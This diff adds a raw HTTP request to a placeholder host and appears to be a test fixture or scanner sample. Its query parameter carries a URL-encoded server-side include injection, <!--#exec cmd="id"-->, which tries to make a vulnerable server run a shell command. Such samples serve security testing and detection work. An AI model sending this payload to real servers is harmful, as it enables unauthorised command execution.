@@ -1,0 +1,4 @@
+GET /a?q=%3C%21%2D%2D%23%65%78%65%63%20%63%6D%64%3D%22%69%64%22%2D%2D%3E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
